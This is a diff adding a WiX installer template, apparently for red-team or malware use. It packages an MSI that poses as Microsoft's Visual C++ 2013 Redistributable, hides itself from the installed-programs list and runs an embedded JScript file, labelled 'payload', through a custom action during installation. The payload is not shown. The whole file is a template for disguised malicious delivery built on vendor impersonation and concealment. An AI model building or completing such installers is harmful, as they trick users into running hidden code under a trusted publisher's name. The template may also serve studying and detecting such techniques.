@@ -1,0 +1,29 @@
+<Wix xmlns="http://schemas.microsoft.com/wix/2006/wi">
+    <Product Name="Microsoft Visual C++ 2013 Redistributable (64) - 12.0.46151" Manufacturer="Microsoft Corporation" Id="*" UpgradeCode="AAAAAAAA-BBBB-CCCC-DDDD-EEEEEEEEEEEE" Language="1033" Version="12.0.46151">
+        <Package Manufacturer="Microsoft Corporation" InstallerVersion="400" Compressed="yes" InstallPrivileges="limited" InstallScope="perUser" />
+        <Property Id="ARPSYSTEMCOMPONENT" Value="1"/>
+        <Property Id="ARPNOREPAIR" Value="yes" Secure="yes"/>
+        <Property Id="ARPNOMODIFY" Value="yes" Secure="yes"/>
+        <Media Id="1" Cabinet="CHANGEME_1.cab" EmbedCab="yes" CompressionLevel="high"/>
+        <SetDirectory Id="CHANGEME_2" Value="[%LOCALAPPDATA]\VcRedist"/>
+        <Directory Id="TARGETDIR" Name="SourceDir">
+            <Directory Id="CHANGEME_2"/>
+        </Directory>
+        <DirectoryRef Id="CHANGEME_2">
+            <Component Id="CHANGEME_3" Guid="CHANGEME_4">
+                <CreateFolder/>
+            </Component>
+        </DirectoryRef>
+        <Feature Id="MainProgram" Title="Microsoft Visual C++ 2013 Redistributable (64) - 12.0.46151" Level="1">
+            <ComponentRef Id="CHANGEME_3"/>
+        </Feature>
+
+        <!-- JScript payload stored in Binary table -->
+        <Binary Id="CHANGEME_6" SourceFile="payload.js"/>
+        <CustomAction Id="CHANGEME_7" BinaryKey="CHANGEME_6" JScriptCall="RunPayload" Execute="deferred" Return="ignore" Impersonate="yes"/>
+
+        <InstallExecuteSequence>
+            <Custom Action="CHANGEME_7" Before="InstallFinalize">NOT REMOVE</Custom>
+        </InstallExecuteSequence>
+    </Product>
+</Wix>
